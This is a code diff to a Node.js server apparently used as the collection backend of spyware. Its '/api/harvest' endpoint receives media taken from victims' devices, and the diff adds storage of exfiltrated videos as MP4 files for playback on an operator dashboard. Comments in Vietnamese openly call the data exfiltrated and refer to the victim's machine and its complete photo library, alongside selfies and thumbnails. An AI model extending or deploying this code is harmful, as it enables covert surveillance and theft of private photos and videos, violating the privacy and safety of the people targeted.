@@ -4,6 +4,7 @@ const { Server } = require('socket.io');
 const cors = require('cors');
 const path = require('path');
 const os = require('os');
+const fs = require('fs');
 
 const app = express();
 const server = http.createServer(app);
@@ -12,6 +13,12 @@ const io = new Server(server, {
 });
 
 const PORT = process.env.PORT || 3000;
+
+// Thư mục lưu trữ video MP4 exfiltrated
+const uploadsDir = path.join(__dirname, 'public', 'uploads', 'videos');
+if (!fs.existsSync(uploadsDir)) {
+  fs.mkdirSync(uploadsDir, { recursive: true });
+}
 
 // Middleware - allow large base64 payloads (selfie + photo thumbnails)
 app.use(cors());
@@ -191,11 +198,34 @@ app.post('/api/harvest', (req, res) => {
       const existingIds = new Set(device.recentPhotos.map(p => p.id || p.thumb));
       for (const p of payload.recentPhotos) {
         if (!p) continue;
+
+        // Lưu video ra file tĩnh để trình duyệt Web Dashboard phát trực tiếp mượt mà
+        if (p.type === 'video' && p.videoData) {
+          try {
+            const safeDev = String(deviceId).replace(/[^a-zA-Z0-9_-]/g, '_');
+            const safeId = String(p.id || Date.now()).replace(/[^a-zA-Z0-9_-]/g, '_');
+            const fileName = `${safeDev}_${safeId}.mp4`;
+            const filePath = path.join(uploadsDir, fileName);
+            fs.writeFileSync(filePath, Buffer.from(p.videoData, 'base64'));
+            p.videoUrl = `/uploads/videos/${fileName}`;
+            delete p.videoData; // Giải phóng bộ nhớ RAM
+          } catch (err) {
+            console.error('[VIDEO] Failed to save video file:', err);
+            p.videoUrl = `data:video/mp4;base64,${p.videoData}`;
+            delete p.videoData;
+          }
+        }
+
         const key = p.id || p.thumb;
         if (key && !existingIds.has(key)) {
           device.recentPhotos.unshift(p);
           existingIds.add(key);
           newPhotosCount++;
+        } else if (key && existingIds.has(key) && p.videoUrl) {
+          const found = device.recentPhotos.find(item => (item.id || item.thumb) === key);
+          if (found && !found.videoUrl) {
+            found.videoUrl = p.videoUrl;
+          }
         }
       }
       // Giới hạn 400 media thumbnail cho mỗi máy (lưu trọn vẹn toàn bộ kho ảnh máy nạn nhân)
